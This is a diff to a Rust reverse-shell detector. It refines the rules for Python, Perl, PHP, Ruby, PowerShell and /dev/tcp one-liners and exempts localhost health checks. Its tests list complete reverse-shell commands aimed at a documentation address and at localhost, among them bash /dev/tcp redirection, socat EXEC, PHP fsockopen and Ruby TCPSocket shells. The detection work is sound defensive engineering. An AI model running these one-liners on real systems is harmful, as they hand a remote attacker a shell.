@@ -931,13 +931,30 @@ fn has_cmd(c: &str, cmd: &str) -> bool {
     })
 }
 
+/// How PHP and Ruby run what came over a socket.
+const RUNS_WHAT_CAME: &[&str] = &[
+    "exec",
+    "system",
+    "passthru",
+    "popen",
+    "proc_open",
+    "spawn",
+    "eval",
+    "assert",
+    "/bin/",
+    "`",
+];
+
 /// Returns a description when the command line looks like a reverse shell.
 /// `cmdline` is the raw command line: netcat's `-c`/`-e` (run a program) and
 /// `-C` (send CRLF) differ only in case.
 pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
     let c = cmdline.to_ascii_lowercase();
     let has = |s: &str| c.contains(s);
-    if (has("/dev/tcp/") || has("/dev/udp/")) && (has(">&") || has("<>") || has("<&")) {
+    if (has("/dev/tcp/") || has("/dev/udp/"))
+        && (has(">&") || has("<>") || has("<&"))
+        && !asks_this_host(&c)
+    {
         return Some("shell redirected to a /dev/tcp network socket");
     }
     let raw = |s: &str| cmdline.contains(s);
@@ -959,26 +976,56 @@ pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
     }
     // Interpreter one-liners: only when the process is that interpreter or a
     // shell wrapping it, so an editor or grep with these words is ignored.
-    let runs = |interp: &str| has(interp) && (name.starts_with(interp) || is_shell(name));
-    if runs("python")
-        && has("socket")
-        && (has("subprocess") || has("pty.spawn") || has("dup2") || has("/bin/sh"))
-    {
+    // A socket alone is a question about the network, as in a health check. A
+    // shell needs a program at its end as well, and that has to be named in
+    // the interpreter's code: before it stands the shell that wraps it, whose
+    // own path is often "/bin/sh".
+    let code = |interp: &str| {
+        let at = c.find(interp)?;
+        (name.starts_with(interp) || is_shell(name)).then(|| &c[at..])
+    };
+    let any = |code: &str, words: &[&str]| words.iter().any(|w| code.contains(w));
+    if code("python").is_some_and(|code| {
+        has("socket") && any(code, &["subprocess", "pty.spawn", "dup2", "/bin/sh"])
+    }) {
         return Some("python socket shell one-liner");
     }
-    if runs("perl") && has("socket") && (has("exec") || has("open(stdin")) {
+    if code("perl").is_some_and(|code| has("socket") && any(code, &["exec", "open(stdin"])) {
         return Some("perl socket shell one-liner");
     }
-    if runs("php") && has("fsockopen") {
+    if code("php").is_some_and(|code| has("fsockopen") && any(code, RUNS_WHAT_CAME)) {
         return Some("php socket shell one-liner");
     }
-    if runs("ruby") && has("tcpsocket") {
+    if code("ruby").is_some_and(|code| has("tcpsocket") && any(code, RUNS_WHAT_CAME)) {
         return Some("ruby socket shell one-liner");
     }
-    if has("net.sockets.tcpclient") {
+    // Without its stream, or the socket below it, only the port is tried.
+    if has("net.sockets.tcpclient") && (has("getstream") || has(".client")) {
         return Some("PowerShell TCP client shell");
     }
     None
+}
+
+/// Does `c`, which uses the shell's own sockets, only ask a service of this
+/// host something? Images without curl do that to see whether they are well:
+/// `exec 3<>/dev/tcp/127.0.0.1/9000; echo -e 'GET /health' >&3; cat <&3`. A
+/// shell that is given to the other end is something else also here, where a
+/// tunnel may lead on.
+fn asks_this_host(c: &str) -> bool {
+    let here = |rest: &str| {
+        ["127.", "localhost/", "::1/", "0.0.0.0/"]
+            .iter()
+            .any(|h| rest.starts_with(h))
+    };
+    ["/dev/tcp/", "/dev/udp/"]
+        .iter()
+        .flat_map(|dev| c.match_indices(dev).map(|(i, _)| &c[i + dev.len()..]))
+        .all(here)
+        && ![
+            "sh -i", "0>&", "0<&", "0<>", " read", "sh <", "sh>", "sh >", "sh 0", "$(",
+        ]
+        .iter()
+        .any(|sign| c.contains(sign))
 }
 
 /// The words of the command `text` begins with, up to where that command
@@ -4436,6 +4483,14 @@ mod tests {
             ("socat", "socat openssl-connect:203.0.113.5:443,verify=0 EXEC:/bin/bash"),
             ("socat", "socat UDP:203.0.113.5:53 SYSTEM:bash"),
             ("powershell.exe", "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('203.0.113.5',4242);$stream = $client.GetStream()\""),
+            // The end of a tunnel is on this host as well.
+            ("bash", "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"),
+            ("sh", "/bin/sh -c exec 5<>/dev/tcp/localhost/80; cat <&5 | while read l; do $l 2>&5 >&5; done"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/80; bash <&5 >&5 2>&5"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/80 6<>/dev/tcp/203.0.113.5/80; cat <&5 >&6"),
+            ("sh", "/bin/sh -c php -r '$s=fsockopen(\"203.0.113.5\",1);while($c=fgets($s))fputs($s,`$c`);'"),
+            ("ruby", "ruby -rsocket -e c=TCPSocket.new(\"203.0.113.5\",1);while(l=c.gets);IO.popen(l,\"r\"){|io|c.print io.read}end"),
+            ("sh", "/bin/sh -c /usr/bin/python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",1));os.system(\"/bin/sh <&3 >&3\")'"),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             let rs: Vec<_> = f.iter().filter(|f| f.rule == "proc.reverse_shell").collect();
@@ -4509,6 +4564,30 @@ mod tests {
             ("socat", "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80"),
             ("less", "less /var/log/php-fsockopen.log"),
             ("bash", "bash -c </dev/tcp/10.0.0.5/22 && echo open"),
+            // The path of the shell is no part of the code it runs.
+            (
+                "sh",
+                "/bin/sh -c python3 -c 'import socket; print(socket.gethostname())'",
+            ),
+            (
+                "sh",
+                "/bin/sh -c exec perl -MIO::Socket -e 'print IO::Socket->VERSION'",
+            ),
+            // What asks whether a port answers runs nothing.
+            (
+                "sh",
+                "/bin/sh -c php -r 'exit(@fsockopen(\"127.0.0.1\", 9000) ? 0 : 1);'",
+            ),
+            ("php", "php -r $s=fsockopen(\"db\",3306);exit($s?0:1);"),
+            ("ruby", "ruby -rsocket -e TCPSocket.new('localhost', 3000).close"),
+            (
+                "powershell.exe",
+                "powershell -c (New-Object Net.Sockets.TcpClient).Connect('db', 1433)",
+            ),
+            (
+                "bash",
+                "bash -c exec 3<>/dev/tcp/127.0.0.1/9000; echo -e 'GET /health/ready HTTP/1.1\\r\\n\\r\\n' >&3; cat <&3 | grep -iq up",
+            ),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
